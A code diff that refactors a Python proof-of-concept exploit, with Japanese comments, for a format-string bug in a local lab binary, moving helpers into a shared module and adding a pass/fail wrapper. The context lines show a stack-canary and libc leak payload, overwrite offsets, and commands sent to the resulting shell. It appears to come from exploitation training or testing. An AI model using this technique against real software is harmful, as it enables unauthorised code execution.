@@ -1,4 +1,5 @@
-#!/usr/bin/env python3
+"""exploit_fmt.py の段階。"""
+from .common import *  # noqa: F401,F403
 # -*- coding: utf-8 -*-
 """
 hello_fmt (printf(buf) の書式文字列バグ) に対する PoC。
@@ -23,18 +24,9 @@ hello_fmt (printf(buf) の書式文字列バグ) に対する PoC。
 
 学習・検証目的のみ。自分が管理する環境でのみ使用すること。
 """
-import os
-import pty
-import select
-import subprocess
-import termios
-import time
 
-from pwn import *
 
-from x64qemu import argv, binary, libc_base, libc_elf, libc_for, spawn
 
-context.clear(arch="amd64", os="linux", log_level="info")
 
 BIN = "hello_fmt"
 OFF_CANARY = 264          # gdb: buf→canary
@@ -44,47 +36,19 @@ OFF_RIP = 280             # gdb: buf→saved RIP
 BAD = b"\t\n\x0b\x0c\r \x04"
 
 
-def _set_tty(fd):
-    iflag, oflag, cflag, lflag, isp, osp, cc = termios.tcgetattr(fd)
-    iflag &= ~(termios.IXON | termios.IXOFF | termios.ICRNL | termios.INLCR
-               | termios.ISTRIP | termios.IGNCR)
-    oflag &= ~termios.OPOST
-    lflag &= ~(termios.ECHO | termios.ECHOE | termios.ECHOK | termios.ECHONL
-               | termios.ISIG | termios.IEXTEN)
-    lflag |= termios.ICANON
-    cc = list(cc)
-    for k in (termios.VERASE, termios.VKILL, termios.VWERASE, termios.VREPRINT,
-              termios.VLNEXT, termios.VINTR, termios.VQUIT, termios.VSUSP):
-        cc[k] = b"\x00"
-    cc[termios.VEOF] = b"\x04"
-    termios.tcsetattr(fd, termios.TCSANOW, [iflag, oflag, cflag, lflag, isp, osp, cc])
 
 
-def _read_for(fd, t=0.4):
-    out, end = b"", time.time() + t
-    while time.time() < end:
-        r, _, _ = select.select([fd], [], [], 0.05)
-        if r:
-            try:
-                d = os.read(fd, 4096)
-            except OSError:
-                break
-            if not d:
-                break
-            out += d
-            end = time.time() + t
-    return out
 
 
 def attempt(libc):
     m, s = pty.openpty()
-    _set_tty(s)
+    set_tty(s)
     p = subprocess.Popen(argv(BIN), stdin=s, stdout=s, stderr=s, close_fds=True)
 
     # --- 1) 書式文字列でリーク（ループ中なので EOF 不要）---
     os.write(m, b"%39$p.%41$p\n")
     time.sleep(0.15)
-    line = _read_for(m).split(b"\n")[0]
+    line = read_for(m).split(b"\n")[0]
     try:
         canary_s, libcret_s = line.split(b".")
         canary = int(canary_s, 16)
@@ -122,7 +86,7 @@ def attempt(libc):
     # --- 4) 対話シェルへコマンド送出(スペース可) ---
     os.write(m, b"id; hostname; echo PWNED_FULL_MITIGATION\n")
     time.sleep(0.4)
-    out = _read_for(m, 0.6)
+    out = read_for(m, 0.6)
     p.kill(); os.close(m); os.close(s)
 
     if b"PWNED_FULL_MITIGATION" in out or b"uid=" in out:
@@ -146,5 +110,19 @@ def main():
     log.error("失敗しました")
 
 
-if __name__ == "__main__":
-    main()
+def run() -> bool:
+    """段階を実行して成否だけを返す（CLI が RESULT 行を出す）。
+
+    旧スクリプトの `main()` は「成功なら return 0 / 失敗なら return 1」のもの、
+    何も返さず print で終わるもの、`sys.exit(0/1)` で終わるものが混在しているので、
+    3つとも同じ意味に畳む（None は成功、SystemExit はそのコード）。
+    """
+    try:
+        rc = main()
+    except SystemExit as e:
+        rc = e.code if isinstance(e.code, int) else (0 if e.code is None else 1)
+    if rc is None:            # print だけで終わる段階は成功扱い
+        return True
+    if isinstance(rc, bool):  # True/False を返す段階（mprotect）
+        return rc
+    return rc == 0            # 0/1 を返す段階
